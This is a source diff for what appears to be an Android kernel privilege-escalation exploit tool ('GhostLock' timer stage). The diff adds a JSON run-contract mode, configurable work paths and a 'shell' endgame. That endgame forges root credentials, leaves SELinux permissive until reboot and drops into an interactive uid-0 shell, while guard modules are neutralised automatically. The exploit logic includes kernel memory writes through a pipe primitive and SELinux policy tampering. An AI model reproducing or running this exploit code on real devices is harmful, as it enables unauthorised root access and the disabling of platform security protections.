@@ -136,7 +136,7 @@ static int g_guard_neutralise_auto = 0;
 static int g_guard_neutralise_tp = 0;
 /* Directory holding vgo-helper-<kmi>.ko (GHOSTLOCK_GUARD_HELPER_DIR or
  * --guard-helper-dir); the fake-root child loads it after the load gate. */
-static char g_guard_helper_dir[256];
+static char g_guard_helper_dir[512];
 
 #define STATIC_TIMER_SITE (g_kbuild->static_timer_site)
 #define TIMER_SITE_LOW21 (g_kbuild->timer_site_low21)
@@ -202,12 +202,21 @@ static const char *g_profile_path;
 /* The staged handoff target list, one `kind|package|source|kmi` line each;
  * NULL on a probe or when the service supplied none (fails closed). */
 static const char *g_handoff_targets_path;
-#define HANDOFF_SCRIPT_PATH "/data/local/tmp/ksu_stage.sh"
-/* The handoff core's log when its sidecar carries LOG='' (the fake-cred
- * stage); keep in sync with the default in core/handoff/handoff.sh. */
-#define TIMER_HANDOFF_LOG "/data/local/tmp/.timer_handoff.log"
 #define HANDOFF_MAX_TARGETS 16
 #define HANDOFF_TARGET_MAX 1200
+/* Per-run paths. The /data/local/tmp defaults keep the legacy CLI serving;
+ * `--run` fills them from the document's `work` block (the KDP stage script
+ * stays on the short legacy path: its scratch layout holds 32 bytes). */
+static char g_stage_script[512] = "/data/local/tmp/ksu_stage.sh";
+static char g_handoff_log[512] = "/data/local/tmp/.timer_handoff.log";
+static char g_kdp_log_file[512] = "/data/local/tmp/.timer_kdp.log";
+static char g_policy_tmp[512] = "/data/local/tmp/.timer_selinux_policy";
+static char g_work_dir[512] = "/data/local/tmp";
+static char g_sgpatch_dir[512];
+static int g_run_mode;
+static int g_shell_endgame;
+static char g_run_targets[HANDOFF_MAX_TARGETS][HANDOFF_TARGET_MAX];
+static int g_run_target_count;
 
 #define CHILD_HELLO 0x52445931
 struct child_hello { int magic; int cpu; int ok; };
@@ -593,7 +602,7 @@ static int g_wake_fd = -1;
 
 static int wake_create(void)
 {
-    char path[64];
+    char path[600];
     int fd;
 
 #ifdef SYS_memfd_create
@@ -603,7 +612,7 @@ static int wake_create(void)
 #endif
     if (fd < 0)
     {
-        snprintf(path, sizeof path, "/data/local/tmp/.gl-wake-%d", (int)getpid());
+        snprintf(path, sizeof path, "%s/.gl-wake-%d", g_work_dir, (int)getpid());
         fd = open(path, O_RDWR | O_CREAT | O_EXCL, 0600);
         if (fd >= 0)
             (void)unlink(path);
@@ -3701,7 +3710,16 @@ static void write_handoff_sidecar(const char *script)
     int count = 0;
     FILE *out;
 
-    if (g_handoff_targets_path)
+    if (g_run_mode)
+    {
+        for (int i = 0; i < g_run_target_count && count < HANDOFF_MAX_TARGETS;
+             i++)
+        {
+            snprintf(lines[count], HANDOFF_TARGET_MAX, "%s", g_run_targets[i]);
+            count++;
+        }
+    }
+    else if (g_handoff_targets_path)
     {
         FILE *in = fopen(g_handoff_targets_path, "r");
 
@@ -3725,13 +3743,13 @@ static void write_handoff_sidecar(const char *script)
     out = fopen(path, "w");
     if (!out)
         return;
-    /* The timer's log is stdout (the service captures it); the core keeps its
-     * own line stream there and appends nothing to a file. The KDP mode's
-     * helper runs detached, so it names a file instead. */
+    /* The KDP mode's helper runs detached, so its log names a file; the fake
+     * stage's log names the work-dir file the parent dumps after the worker
+     * exits (its stdout is denied once enforcing returns). */
     if (g_kdp_log_path && g_kdp_log_path[0] && !strchr(g_kdp_log_path, '\''))
         fprintf(out, "LOG='%s'\n", g_kdp_log_path);
     else
-        fprintf(out, "LOG=''\n");
+        fprintf(out, "LOG='%s'\n", g_handoff_log);
     fprintf(out, "SAFE_MODE=0\nVRKO_SELINUX_BLOCK='auto'\n"
                  "MODULE_PATH=''\nMODULE_KO=''\nTARGETS='");
     /* App-generated wire entries: no single quote can appear (paths and
@@ -3743,7 +3761,8 @@ static void write_handoff_sidecar(const char *script)
      * sgpatch_load reads it; an unset or quote-bearing value is written empty,
      * where the core logs `staged=none` and continues. */
     {
-        const char *sgpatch_dir = getenv("GHOSTLOCK_SGPATCH_DIR");
+        const char *sgpatch_dir = g_sgpatch_dir[0] ? g_sgpatch_dir
+                                                   : getenv("GHOSTLOCK_SGPATCH_DIR");
 
         if (sgpatch_dir && sgpatch_dir[0] && !strchr(sgpatch_dir, '\''))
             fprintf(out, "SGPATCH_DIR='%s'\n", sgpatch_dir);
@@ -3760,7 +3779,7 @@ static void write_handoff_sidecar(const char *script)
 /* The shared core, written verbatim, plus the one call that runs it. */
 static void write_ksu_script(void)
 {
-    FILE *out = fopen(HANDOFF_SCRIPT_PATH, "w");
+    FILE *out = fopen(g_stage_script, "w");
 
     if (!out)
         return;
@@ -3775,10 +3794,12 @@ static void write_ksu_script(void)
          * policy (which re-derives policycap[] via security_load_policycaps)
          * and reset the cached checkreqprot. Same two steps as GhostLock's W1
          * fixup. */
+        fprintf(out,
+                "\necho 0 > /sys/fs/selinux/checkreqprot 2>/dev/null\n"
+                "TPOL='%s'\n"
+                "T_I=1\n",
+                g_policy_tmp);
         fputs(
-            "\necho 0 > /sys/fs/selinux/checkreqprot 2>/dev/null\n"
-            "TPOL=/data/local/tmp/.timer_selinux_policy\n"
-            "T_I=1\n"
             "T_LRC=1\n"
             "while [ \"$T_I\" -le 3 ]; do\n"
             "  if cat /sys/fs/selinux/policy >\"$TPOL\" 2>/dev/null; then\n"
@@ -3809,14 +3830,28 @@ static void write_ksu_script(void)
             "done\n"
             "rm -f \"$TPOL\"\n", out);
     }
-    fputs("\nhandoff_run\n", out);
+    if (g_shell_endgame)
+    {
+        /* Root-shell endgame: the fake path's SELinux pointer write and the
+         * policy repair above leave the device permissive; the worker then
+         * becomes an interactive uid-0 shell instead of a manager handoff.
+         * Enforcing is never restored, so the device stays permissive until
+         * reboot (the parent below keeps holding the fake cred page). */
+        fputs("\necho \"[stage] root shell: no handoff; SELinux stays permissive until reboot\"\n"
+              "echo \"[stage] root shell: type exit to end the session\"\n"
+              "exec /system/bin/sh -i\n", out);
+    }
+    else
+    {
+        fputs("\nhandoff_run\n", out);
+    }
     fclose(out);
-    (void)chmod(HANDOFF_SCRIPT_PATH, 0755);
-    write_handoff_sidecar(HANDOFF_SCRIPT_PATH);
+    (void)chmod(g_stage_script, 0755);
+    write_handoff_sidecar(g_stage_script);
     /* Pre-create the handoff log writable by both the fake-cred worker (root)
      * and this parent (shell uid), which reads it after the worker exits. */
     {
-        int fd = open(TIMER_HANDOFF_LOG,
+        int fd = open(g_handoff_log,
                       O_CREAT | O_TRUNC | O_WRONLY, 0666);
 
         if (fd >= 0)
@@ -3832,15 +3867,15 @@ static void write_ksu_script(void)
  * repair block is unnecessary; the core's restore_enforce puts enforcing back. */
 static int write_kdp_script(void)
 {
-    FILE *out = fopen(HANDOFF_SCRIPT_PATH, "w");
+    FILE *out = fopen(g_stage_script, "w");
 
     if (!out)
         return -1;
     fputs(kHandoffScript, out);
     fputs("\nhandoff_run\n", out);
     fclose(out);
-    (void)chmod(HANDOFF_SCRIPT_PATH, 0755);
-    write_handoff_sidecar(HANDOFF_SCRIPT_PATH);
+    (void)chmod(g_stage_script, 0755);
+    write_handoff_sidecar(g_stage_script);
     return 0;
 }
 
@@ -3880,7 +3915,7 @@ static int read_enforce_quiet(void)
  * its stdout, which the service captures into the run log. */
 static void dump_handoff_log(void)
 {
-    FILE *f = fopen(TIMER_HANDOFF_LOG, "r");
+    FILE *f = fopen(g_handoff_log, "r");
     char line[512];
     int n = 0;
 
@@ -3900,7 +3935,7 @@ static void dump_handoff_log(void)
         }
     }
     fclose(f);
-    (void)unlink(TIMER_HANDOFF_LOG);
+    (void)unlink(g_handoff_log);
 }
 
 static int read_enforce(void)
@@ -6121,9 +6156,8 @@ static int kdp_main(struct timer_profile *profile, unsigned char *raw)
     uint64_t path_va, script_va, envp_va;
     int verified = 0, installed = 0, triggered = 0, summary = 0;
     int log_n = 0;
-    const char *log_path = "/data/local/tmp/.timer_kdp.log";
+    const char *log_path = g_kdp_log_file;
     static const char s_path[] = "/system/bin/sh";
-    static const char s_script[] = "/data/local/tmp/ksu_stage.sh";
     static const char s_env0[] = "PATH=/system/bin:/system/xbin:/vendor/bin";
     static const char s_env1[] = "HOME=/";
     static const char s_env2[] = "TMPDIR=/data/local/tmp";
@@ -6247,7 +6281,8 @@ static int kdp_main(struct timer_profile *profile, unsigned char *raw)
     envp_va = scratch_va + 0x600;
     {
         int ok = pipe_rw_write(prw, path_va, s_path, sizeof s_path) == 0 &&
-                 pipe_rw_write(prw, script_va, s_script, sizeof s_script) == 0 &&
+                 pipe_rw_write(prw, script_va, g_stage_script,
+                               strlen(g_stage_script) + 1) == 0 &&
                  pipe_rw_write(prw, scratch_va + 0x440, s_env0,
                                sizeof s_env0) == 0 &&
                  pipe_rw_write(prw, scratch_va + 0x480, s_env1,
@@ -6792,9 +6827,7 @@ static int wait_child_main(const char *mode, int wake_fd, int start_cpu)
             w = fork();
             if (w == 0)
             {
-                char *const av[] = {(char *)"sh",
-                                    (char *)"/data/local/tmp/ksu_stage.sh",
-                                    NULL};
+                char *const av[] = {(char *)"sh", g_stage_script, NULL};
 
                 execve("/system/bin/sh", av, envp);
                 _exit(127);
@@ -7064,6 +7097,321 @@ static int probe_main(const char *profile_path)
  * storage and in the shell-writable temp dir.  Readable by the app uid in the
  * home and by the shell uid on the Shizuku path, so either launch route can
  * enable a diagnostic with one pushed file. */
+/* --- run contract document (`--run <run.json>`) --------------------------- */
+
+struct timer_run_doc
+{
+    char mode[32];
+    char endgame[16];
+    char work_dir[512];
+    int has_work_dir;
+    char guard_assets[512];
+    char tuning[512];
+    int target_count;
+    char targets[HANDOFF_MAX_TARGETS][HANDOFF_TARGET_MAX];
+};
+
+static int run_doc_fail(char *err, size_t errlen, const char *fmt, ...)
+{
+    va_list ap;
+
+    if (err && errlen)
+    {
+        va_start(ap, fmt);
+        vsnprintf(err, errlen, fmt, ap);
+        va_end(ap);
+    }
+    return -1;
+}
+
+static int run_doc_safe(const char *s)
+{
+    return strchr(s, '\'') == NULL && strchr(s, '\n') == NULL &&
+           strchr(s, '\r') == NULL;
+}
+
+static int run_doc_opt_string(const struct gl_json_value *object,
+                              const char *key, char *out, size_t cap,
+                              char *err, size_t errlen)
+{
+    const struct gl_json_value *v = gl_json_get(object, key);
+    size_t n;
+
+    out[0] = '\0';
+    if (!v || v->type == GL_JSON_NULL)
+        return 0;
+    if (v->type != GL_JSON_STRING)
+        return run_doc_fail(err, errlen, "run: %s is not a string", key);
+    n = strlen(v->string);
+    if (n >= cap)
+        return run_doc_fail(err, errlen, "run: %s is too long", key);
+    if (!run_doc_safe(v->string))
+        return run_doc_fail(err, errlen,
+                            "run: %s contains a quote or newline", key);
+    memcpy(out, v->string, n + 1);
+    return 0;
+}
+
+static int parse_timer_run_document(const char *path, struct timer_run_doc *out,
+                                    char *err, size_t errlen)
+{
+    FILE *f;
+    char *text;
+    size_t len = 0;
+    struct gl_json_document doc;
+    const struct gl_json_value *root;
+    int ok = 0;
+
+    if (err && errlen)
+        err[0] = '\0';
+    memset(out, 0, sizeof *out);
+    snprintf(out->endgame, sizeof out->endgame, "handoff");
+    f = fopen(path, "rb");
+    if (!f)
+        return run_doc_fail(err, errlen, "run: cannot open %s (errno=%d)", path,
+                            errno);
+    text = malloc(GL_JSON_MAX_DOCUMENT + 1);
+    if (!text)
+    {
+        fclose(f);
+        return run_doc_fail(err, errlen, "run: out of memory");
+    }
+    while (len < GL_JSON_MAX_DOCUMENT + 1)
+    {
+        size_t n = fread(text + len, 1, GL_JSON_MAX_DOCUMENT + 1 - len, f);
+
+        if (n == 0)
+            break;
+        len += n;
+    }
+    fclose(f);
+    if (len == 0 || len > GL_JSON_MAX_DOCUMENT)
+    {
+        free(text);
+        return run_doc_fail(err, errlen, "run: %s is empty or exceeds %u bytes",
+                            path, (unsigned)GL_JSON_MAX_DOCUMENT);
+    }
+    if (gl_json_parse(text, len, &doc, err, errlen) != 0)
+    {
+        free(text);
+        return -1;
+    }
+    free(text);
+    root = &doc.root;
+    do
+    {
+        const struct gl_json_value *v;
+        const struct gl_json_value *work;
+
+        if (root->type != GL_JSON_OBJECT)
+        {
+            run_doc_fail(err, errlen, "run: the document must be an object");
+            break;
+        }
+        v = gl_json_get(root, "mode");
+        if (!v || v->type != GL_JSON_STRING)
+        {
+            run_doc_fail(err, errlen, "run: mode is required");
+            break;
+        }
+        if (strcmp(v->string, "timer") && strcmp(v->string, "timer_kdp"))
+        {
+            run_doc_fail(err, errlen,
+                         "run: mode '%s' is not a libtimer.so operation",
+                         v->string);
+            break;
+        }
+        snprintf(out->mode, sizeof out->mode, "%s", v->string);
+        v = gl_json_get(root, "endgame");
+        if (v && v->type != GL_JSON_NULL)
+        {
+            if (v->type != GL_JSON_STRING)
+            {
+                run_doc_fail(err, errlen, "run: endgame is not a string");
+                break;
+            }
+            if (strcmp(v->string, "handoff") && strcmp(v->string, "shell"))
+            {
+                run_doc_fail(err, errlen,
+                             "run: endgame '%s' is not handoff|shell",
+                             v->string);
+                break;
+            }
+            snprintf(out->endgame, sizeof out->endgame, "%s", v->string);
+        }
+        if (!strcmp(out->mode, "timer_kdp") && !strcmp(out->endgame, "shell"))
+        {
+            run_doc_fail(err, errlen,
+                         "run: endgame=shell is not available for timer_kdp");
+            break;
+        }
+        work = gl_json_get(root, "work");
+        if (work && work->type != GL_JSON_NULL)
+        {
+            static const char *const keys[] = {
+                "dir", "debug", "ksu_log", "run_dir", "tuning", "guard_assets",
+            };
+            char scratch[512];
+
+            if (work->type != GL_JSON_OBJECT)
+            {
+                run_doc_fail(err, errlen, "run: work is not an object");
+                break;
+            }
+            if (gl_json_check_keys(work, keys, sizeof keys / sizeof keys[0],
+                                   "work", err, errlen) != 0)
+                break;
+            v = gl_json_get(work, "dir");
+            if (!v || v->type != GL_JSON_STRING)
+            {
+                run_doc_fail(err, errlen, "run: work.dir is required");
+                break;
+            }
+            if (strlen(v->string) >= sizeof out->work_dir ||
+                !run_doc_safe(v->string))
+            {
+                run_doc_fail(err, errlen,
+                             "run: work.dir is too long or unsafe");
+                break;
+            }
+            snprintf(out->work_dir, sizeof out->work_dir, "%s", v->string);
+            out->has_work_dir = 1;
+            if (run_doc_opt_string(work, "debug", scratch, sizeof scratch, err,
+                                   errlen) != 0 ||
+                run_doc_opt_string(work, "ksu_log", scratch, sizeof scratch, err,
+                                   errlen) != 0 ||
+                run_doc_opt_string(work, "run_dir", scratch, sizeof scratch, err,
+                                   errlen) != 0 ||
+                run_doc_opt_string(work, "tuning", out->tuning,
+                                   sizeof out->tuning, err, errlen) != 0 ||
+                run_doc_opt_string(work, "guard_assets", out->guard_assets,
+                                   sizeof out->guard_assets, err, errlen) != 0)
+                break;
+        }
+        v = gl_json_get(root, "handoff");
+        if (v && v->type != GL_JSON_NULL)
+        {
+            static const char *const hkeys[] = {"targets"};
+            static const char *const tkeys[] = {"kind", "package", "source", "kmi"};
+            const struct gl_json_value *targets;
+
+            if (v->type != GL_JSON_OBJECT)
+            {
+                run_doc_fail(err, errlen, "run: handoff is not an object");
+                break;
+            }
+            if (gl_json_check_keys(v, hkeys, 1, "handoff", err, errlen) != 0)
+                break;
+            targets = gl_json_get(v, "targets");
+            if (targets && targets->type != GL_JSON_NULL)
+            {
+                const struct gl_json_member *item;
+                int bad = 0;
+
+                if (targets->type != GL_JSON_ARRAY)
+                {
+                    run_doc_fail(err, errlen,
+                                 "run: handoff.targets is not an array");
+                    break;
+                }
+                for (item = targets->members; item && !bad; item = item->next)
+                {
+                    const struct gl_json_value *obj = item->value;
+                    const struct gl_json_value *kind;
+                    const struct gl_json_value *package;
+                    const struct gl_json_value *source;
+                    const struct gl_json_value *kmi;
+                    char line[HANDOFF_TARGET_MAX];
+                    int n;
+
+                    if (!obj || obj->type != GL_JSON_OBJECT ||
+                        gl_json_check_keys(obj, tkeys,
+                                           sizeof tkeys / sizeof tkeys[0],
+                                           "handoff.targets[]", err,
+                                           errlen) != 0)
+                    {
+                        bad = 1;
+                        break;
+                    }
+                    kind = gl_json_get(obj, "kind");
+                    package = gl_json_get(obj, "package");
+                    source = gl_json_get(obj, "source");
+                    kmi = gl_json_get(obj, "kmi");
+                    if (!kind || kind->type != GL_JSON_STRING ||
+                        !package || package->type != GL_JSON_STRING ||
+                        !source || source->type != GL_JSON_STRING ||
+                        (kmi && kmi->type != GL_JSON_NULL &&
+                         kmi->type != GL_JSON_STRING))
+                    {
+                        run_doc_fail(err, errlen,
+                                     "run: handoff target fields are malformed");
+                        bad = 1;
+                        break;
+                    }
+                    if (strcmp(kind->string, "ksu") &&
+                        strcmp(kind->string, "magisk"))
+                    {
+                        run_doc_fail(err, errlen,
+                                     "run: handoff target kind '%s' is not ksu|magisk",
+                                     kind->string);
+                        bad = 1;
+                        break;
+                    }
+                    if (!package->string[0] || !source->string[0] ||
+                        !run_doc_safe(kind->string) ||
+                        !run_doc_safe(package->string) ||
+                        !run_doc_safe(source->string) ||
+                        (kmi && kmi->type == GL_JSON_STRING &&
+                         !run_doc_safe(kmi->string)) ||
+                        strchr(kind->string, '|') ||
+                        strchr(package->string, '|') ||
+                        strchr(source->string, '|') ||
+                        (kmi && kmi->type == GL_JSON_STRING &&
+                         strchr(kmi->string, '|')))
+                    {
+                        run_doc_fail(err, errlen,
+                                     "run: handoff target contains '|', a quote or a newline");
+                        bad = 1;
+                        break;
+                    }
+                    if (out->target_count >= HANDOFF_MAX_TARGETS)
+                    {
+                        run_doc_fail(err, errlen, "run: too many handoff targets");
+                        bad = 1;
+                        break;
+                    }
+                    n = snprintf(line, sizeof line, "%s|%s|%s|%s",
+                                 kind->string, package->string, source->string,
+                                 (kmi && kmi->type == GL_JSON_STRING)
+                                     ? kmi->string
+                                     : "");
+                    if (n <= 0 || n >= (int)sizeof line)
+                    {
+                        run_doc_fail(err, errlen,
+                                     "run: handoff target entry is too long");
+                        bad = 1;
+                        break;
+                    }
+                    snprintf(out->targets[out->target_count], HANDOFF_TARGET_MAX,
+                             "%s", line);
+                    out->target_count++;
+                }
+                if (bad)
+                    break;
+            }
+        }
+        if (!strcmp(out->endgame, "handoff") && out->target_count == 0)
+        {
+            run_doc_fail(err, errlen,
+                         "run: endgame=handoff requires handoff.targets");
+            break;
+        }
+        ok = 1;
+    } while (0);
+    gl_json_free(&doc);
+    return ok ? 0 : -1;
+}
+
 static int main_marker(const char *name, char *out, size_t n)
 {
     static const char *const dirs[] = { NULL, "/sdcard", "/data/local/tmp" };
@@ -7082,7 +7430,7 @@ static int main_marker(const char *name, char *out, size_t n)
     return 0;
 }
 
-int main(int argc, char **argv)
+static int timer_main(int argc, char **argv)
 {
     unsigned char *raw;
     int shell_mode = 0, leak_only = 0, ids_only = 0;
@@ -7095,6 +7443,8 @@ int main(int argc, char **argv)
     const char *vr_tag_clear = NULL;
     int verdict_stderr = 0;
     const char *mode;
+    const char *run_path = NULL;
+    const char *run_internal_mode = NULL;
     /* The CPU this process started on: for the leak child this is the CPU
      * the execve (and its cred allocation) ran on, sampled before any
      * startup work (marker probes, the profile parse) can migrate the task.
@@ -7275,6 +7625,12 @@ int main(int argc, char **argv)
             argi++;
             continue;
         }
+        if (!strcmp(argv[argi], "--run") && argi + 1 < argc)
+        {
+            run_path = argv[argi + 1];
+            argi += 2;
+            continue;
+        }
         if (!strcmp(argv[argi], "--verdict-stderr"))
         {
             verdict_stderr = 1;
@@ -7283,12 +7639,81 @@ int main(int argc, char **argv)
         }
         break;
     }
+    if (run_path)
+    {
+        static struct timer_run_doc rd;
+        char rerr[256] = {0};
+
+        if (profile_path)
+        {
+            logf("[-] --run cannot be combined with --profile\n");
+            return 1;
+        }
+        if (parse_timer_run_document(run_path, &rd, rerr, sizeof rerr) != 0)
+        {
+            logf("[-] %s\n", rerr[0] ? rerr : "run: cannot read the run document");
+            return 1;
+        }
+        g_run_mode = 1;
+        verdict_stderr = 1;
+        profile_path = run_path;
+        if (rd.has_work_dir)
+        {
+            snprintf(g_work_dir, sizeof g_work_dir, "%s", rd.work_dir);
+            snprintf(g_handoff_log, sizeof g_handoff_log, "%s/.timer_handoff.log",
+                     rd.work_dir);
+            snprintf(g_kdp_log_file, sizeof g_kdp_log_file, "%s/.timer_kdp.log",
+                     rd.work_dir);
+            snprintf(g_policy_tmp, sizeof g_policy_tmp,
+                     "%s/.timer_selinux_policy", rd.work_dir);
+            /* The KDP stage script path is written into a 32-byte scratch
+             * slot (0x420..0x440), so it stays on the short legacy path. */
+            if (strcmp(rd.mode, "timer") != 0)
+                snprintf(g_stage_script, sizeof g_stage_script,
+                         "/data/local/tmp/ksu_stage.sh");
+            else
+                snprintf(g_stage_script, sizeof g_stage_script,
+                         "%s/ksu_stage.sh", rd.work_dir);
+            setenv("GHOSTLOCK_HOME", rd.work_dir, 1);
+        }
+        if (rd.guard_assets[0])
+        {
+            snprintf(g_guard_helper_dir, sizeof g_guard_helper_dir, "%s",
+                     rd.guard_assets);
+            snprintf(g_sgpatch_dir, sizeof g_sgpatch_dir, "%s", rd.guard_assets);
+        }
+        if (rd.tuning[0] && !tuning_path)
+            tuning_path = rd.tuning;
+        for (int i = 0; i < rd.target_count; i++)
+            snprintf(g_run_targets[i], HANDOFF_TARGET_MAX, "%s", rd.targets[i]);
+        g_run_target_count = rd.target_count;
+        /* Guard neutralisation is automatic in the run contract: the auto
+         * gate, with the tracepoint target when the vr.ko suite is present. */
+        g_guard_neutralise = 1;
+        g_guard_neutralise_auto = 1;
+        {
+            struct vrko_probe probe;
+
+            vrko_probe_modules(&probe);
+            g_guard_neutralise_tp = probe.present ? 1 : 0;
+        }
+        if (!strcmp(rd.mode, "timer"))
+        {
+            run_internal_mode = "fake";
+            if (!strcmp(rd.endgame, "shell"))
+                g_shell_endgame = 1;
+        }
+        else
+        {
+            run_internal_mode = "kdp";
+        }
+    }
     /* One preference feeds both binaries: the app passes the flag, a CLI run
      * can use the same environment variable the native reads. */
     if (!vr_tag_clear)
         vr_tag_clear = getenv("GHOSTLOCK_VRKO_TAG_CLEAR");
     g_vrko_mode = vrko_mode_parse(vr_tag_clear);
-    mode = argi < argc ? argv[argi] : "";
+    mode = run_internal_mode ? run_internal_mode : (argi < argc ? argv[argi] : "");
     g_verdict_stderr = verdict_stderr;
     /* This process becomes the parked holder after a hit; protect its
      * lifetime before anything is planted (a startup-time action, outside
@@ -7920,3 +8345,39 @@ int main(int argc, char **argv)
     logf("[+] done\n");
     return 0;
 }
+
+/* The run contract's terminal verdict record is emitted for `--run`: the
+ * timer parks on a hit and on several failures, so report_verdict on stderr
+ * is the only terminal signal. A clean exit without a record is mapped from
+ * the exit code (layout lost 4, timing miss 5, anything else 1). */
+int main(int argc, char **argv)
+{
+    int run = 0;
+    int rc;
+
+    for (int i = 1; i < argc; i++)
+    {
+        if (!strcmp(argv[i], "--run"))
+        {
+            run = 1;
+            break;
+        }
+    }
+    if (run)
+        g_verdict_stderr = 1;
+    rc = timer_main(argc, argv);
+    if (run)
+    {
+        int code = 1;
+
+        if (rc == 0)
+            code = 0;
+        else if (rc == 4)
+            code = 4;
+        else if (rc == 5)
+            code = 5;
+        report_verdict(code);
+    }
+    return rc;
+}
+
